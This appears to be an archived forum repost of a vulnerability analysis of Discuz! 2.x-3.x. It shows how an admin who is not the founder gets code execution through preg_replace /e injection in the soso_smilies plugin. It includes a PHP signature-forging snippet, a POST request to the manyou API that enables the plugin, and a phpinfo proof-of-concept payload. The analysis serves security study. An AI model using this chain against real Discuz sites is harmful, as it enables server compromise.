@@ -1,0 +1,215 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>discuz!2.x-3.x后台非创始人远程代码执行漏洞分析[转自天工实验室]</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>discuz!2.x-3.x后台非创始人远程代码执行漏洞分析[转自天工实验室]</h1>
+
+<div class="meta">
+
+作者：godblack
+
+<br>
+
+发布时间：2016-06-30 15:34:55
+
+<br>
+
+浏览：17838
+
+&nbsp;&nbsp;
+
+评论：9
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">discuz!2.x-3.x后台非创始人远程代码执行漏洞分析[转自天工实验室]</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2016-06-30 15:34:55</span>
+<span class="meta_comments"><a href="articles-34378.html#comments">9</a></span>
+                        <span class="meta_author"><a href="members-profile-4976.html" title="godblack" rel="author" class="article-meta-data"><i class="fa fa-user"></i>godblack</a></span>
+                        <span class="meta_eyes">17838</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">From：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.tigonsec.org%2F2016%2F06%2Fdiscuz2-x-3-x%25E5%2590%258E%25E5%258F%25B0%25E9%259D%259E%25E5%2588%259B%25E5%25A7%258B%25E4%25BA%25BA%25E8%25BF%259C%25E7%25A8%258B%25E4%25BB%25A3%25E7%25A0%2581%25E6%2589%25A7%25E8%25A1%258C%25E6%25BC%258F%25E6%25B4%259E%25E5%2588%2586%25E6%259E%2590%2F" target="_blank">http://www.tigonsec.org/2016/06/discuz2-x-3-x%E5%90%8E%E5%8F%B0%E9%9D%9E%E5%88%9B%E5%A7%8B%E4%BA%BA%E8%BF%9C%E7%A8%8B%E4%BB%A3%E7%A0%81%E6%89%A7%E8%A1%8C%E6%BC%8F%E6%B4%9E%E5%88%86%E6%9E%90/</a><br>
+<br>
+<strong><font size="5">0x00 前言</font></strong><br>
+<br>
+discuz!2.x-3.x存在一个默认系统插件，存在代码注入。既然是插件，那么不开启情况下需要创始人开启吧？怎么不需要创始人权限了？下面我们来看看，这是一个比较有意思的漏洞。<br>
+<br>
+<strong><font size="5">0x01 漏洞分析</font></strong><br>
+<br>
+soso_smilies插件从dz2.0到最新版本一直存在。我们来直接看看漏洞代码：<br>
+<br>
+source/plugin/soso_smilies/soso.class.php<div id="code0"><pre><code class="php">&nbsp; &nbsp; function discuzcode($param) {<br>
+global $_G;<br>
+if($param[‘caller’] == ‘discuzcode’) {<br>
+$smileyoff = $param[‘param’][1];<br>
+$allowsmilies = $param[‘param’][4];<br>
+$pid = $param[‘param’][12];<br>
+if(!$smileyoff &amp;&amp; $allowsmilies &amp;&amp; strpos($_G[‘discuzcodemessage’], ‘{:soso_’) !== false) {<br>
+$_G[‘discuzcodemessage’] = preg_replace(“/\{\:soso_((e\d+)|(_\d+_\d))\:\}/e”, ‘$this-&gt;_soso_smiles(“\\1”, “‘.$_G[‘setting’][‘maxsmilies’].'”, “‘.$pid.'”)’, $_G[‘discuzcodemessage’], $_G[‘setting’][‘maxsmilies’]);<br>
+}<br>
+} else {<br>
+$_G[‘discuzcodemessage’] = preg_replace(“/\{\:soso_((e\d+)|(_\d+_\d))\:\}/”, ”, $_G[‘discuzcodemessage’]);<br>
+}<br>
+}</code></pre></div>注意到：<div id="code1"><pre><code class="php">$_G[‘discuzcodemessage’] = preg_replace(“/\{\:soso_((e\d+)|(_\d+_\d))\:\}/e”, ‘$this-&gt;_soso_smiles(“\\1”, “‘.$_G[‘setting’][‘maxsmilies’].'”, “‘.$pid.'”)’, $_G[‘discuzcodemessage’], $_G[‘setting’][‘maxsmilies’]);</code></pre></div>preg_replace 的 /e 参数，\\1中的双引号，当然问题不是出现在这里，因为前面正则只能是数字，而数字是不能组成代码注入。但注意到后面参数$_G[‘setting’][‘maxsmilies’]，这个是配置，后台是否可以通过更改配置来造成命令执行呢？答案是可行的。<br>
+<br>
+<strong><font size="5">0x02 漏洞利用</font></strong><br>
+<br>
+后台有较多的配置，使普通管理员就能更改$_G[‘setting’][‘maxsmilies’]值，从而实现命令执行，可如果这个插件不开启呢？（默认不开启），管理插件需要创始人权限呀！非也，我们来看看开启插件的方法。发现除了后台创始人外，还有manyou的地方。<br>
+<br>
+\source\plugin\manyou\Service\App.php<div id="code2"><pre><code class="php">&nbsp; &nbsp; function setPluginAvailable($identifier, $available) {<br>
+$available = intval($available);<br>
+$plugin = C::t(‘common_plugin’)-&gt;fetch_by_identifier($identifier);<br>
+if(!$plugin || !$plugin[‘pluginid’]) {<br>
+throw new Cloud_Service_AppException(‘Cloud plugin: ‘ . $identifier . ‘ not exists!’, 51108);<br>
+}<br>
+C::t(‘common_plugin’)-&gt;update($plugin[‘pluginid’], array(‘available’ =&gt; $available));<br>
+return true;<br>
+}</code></pre></div>而manyou插件有没有开启，取决于值$_G[‘setting’][‘siteuniqueid’]<br>
+<br>
+下面我们来说说利用过程吧！<br>
+<br>
+先激活soso_smilies插件，如已激活，可以略过前面几步，直接跳到最后拿shell<br>
+<br>
+全局 » 域名设置<br>
+通过修改表单更新配置（有权限有设置修改表单的地方也行）<br>
+siteuniqueid<br>
+my_sitekey<br>
+my_siteid<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1606/160630153251dee35eda59cc87.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1606/160630153251dee35eda59cc87.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+提交后，配置的值已被更改。<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1606/160630153235341bee22f5088c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1606/160630153235341bee22f5088c.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+开启插件：<div id="code3"><pre><code class="php">&lt;?php<br>
+$my_sitekey=”123456″;<br>
+$my_siteid=”9999″;<br>
+$apps=array(‘smilies’=&gt;’normal’);<br>
+$params[apps]=$apps;<br>
+echo serialize($params);<br>
+die(md5(‘Cloud|SetApps|’ . serialize($params) . ‘|’ . $my_sitekey));<br>
+?&gt;</code></pre></div>http://localhost/Discuz_X2_SC_UTF8/upload/api/manyou/my.php<br>
+<br>
+POST<br>
+module=Cloud&amp;method=SetApps&amp;params=a:1:{s:4:”apps”;a:1:{s:7:”smilies”;s:6:”normal”;}}&amp;sign=3700828a41be69d741a53887cff552a6<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1606/1606301532a2459ae60646f2ad.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1606/1606301532a2459ae60646f2ad.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+发现插件已经可以用了。<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1606/1606301532cd867914496b77bc.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1606/1606301532cd867914496b77bc.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+更改变量值maxsmilies<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1606/16063015329b6c3a6452b79fad.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1606/16063015329b6c3a6452b79fad.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+这时，在发贴处加入表情，就能执行(注：代码中1{${phpinfo()}}前面 1 是必须的)<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1606/160630153294b882a1a67a13cc.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1606/160630153294b882a1a67a13cc.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<strong><font size="5">0x03 后话</font></strong><br>
+<br>
+这个漏洞比较有意思的是接口方面的问题，其实那个问题可以更严重些，有面有机会再说说。</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/49/76_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-4976.html"><span class="gif_csc" style="color: #9400D3; text-shadow: 2px 2px 5px #9400D3; font-weight: 800;">godblack</span></a><span class="posts">494篇文章</span><span class="posts">1209篇回复</span><span class="verify"><img src="/images/certification.png" alt="T00ls认证专家。" title="T00ls认证专家。"></span>
+        <p><span class="vcard author"><span class="fn">一个高尚的人，一个纯粹的人，一个有道德的人，一个脱离了低级趣味的人，一个有益于人民的人。</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
